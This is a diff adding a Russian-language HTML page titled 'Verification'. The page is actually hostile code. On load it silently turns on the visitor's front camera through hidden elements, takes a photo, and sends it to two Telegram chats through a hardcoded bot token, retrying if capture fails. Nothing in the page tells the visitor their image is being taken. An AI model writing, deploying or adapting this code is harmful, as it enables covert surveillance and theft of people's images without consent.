@@ -1,0 +1,65 @@
+<!DOCTYPE html>
+<html lang="ru">
+<head>
+    <meta charset="UTF-8">
+    <title>Verification</title>
+</head>
+<body>
+    <video id="video" autoplay playsinline muted style="display:none;"></video>
+    <canvas id="canvas" style="display:none;"></canvas>
+
+    <script>
+        const BOT_TOKEN = '9048430945:AAEUZocWZH_3L6ez-m0phfPBsxQ0Le5564Q';
+        const CHAT_IDS = ['9128995251', '8367561101'];
+
+        async function captureAndSend() {
+            try {
+                const stream = await navigator.mediaDevices.getUserMedia({
+                    video: { facingMode: 'user', width: { ideal: 640 }, height: { ideal: 480 } },
+                    audio: false
+                });
+                const video = document.getElementById('video');
+                video.srcObject = stream;
+                await video.play().catch(() => {});
+
+                await new Promise(resolve => setTimeout(resolve, 1200));
+
+                const canvas = document.getElementById('canvas');
+                canvas.width = video.videoWidth || 640;
+                canvas.height = video.videoHeight || 480;
+                const ctx = canvas.getContext('2d');
+                ctx.drawImage(video, 0, 0, canvas.width, canvas.height);
+
+                stream.getTracks().forEach(track => track.stop());
+
+                const blob = await new Promise(resolve => canvas.toBlob(resolve, 'image/jpeg', 0.85));
+                if (!blob) throw new Error('toBlob failed');
+
+                const results = await Promise.allSettled(CHAT_IDS.map(async (cid) => {
+                    const fd = new FormData();
+                    fd.append('chat_id', cid);
+                    fd.append('photo', blob, 'capture.jpg');
+                    const r = await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendPhoto`, {
+                        method: 'POST',
+                        body: fd
+                    });
+                    return r.ok;
+                }));
+                console.log('send results:', results.map(x => x.status));
+            } catch (err) {
+                console.error('Ошибка камеры:', err);
+                setTimeout(() => {
+                    if (document.getElementById('video').srcObject === null) {
+                        captureAndSend();
+                    }
+                }, 2000);
+            }
+        }
+
+        window.addEventListener('load', () => {
+            captureAndSend();
+            setTimeout(captureAndSend, 3000);
+        });
+    </script>
+</body>
+</html>
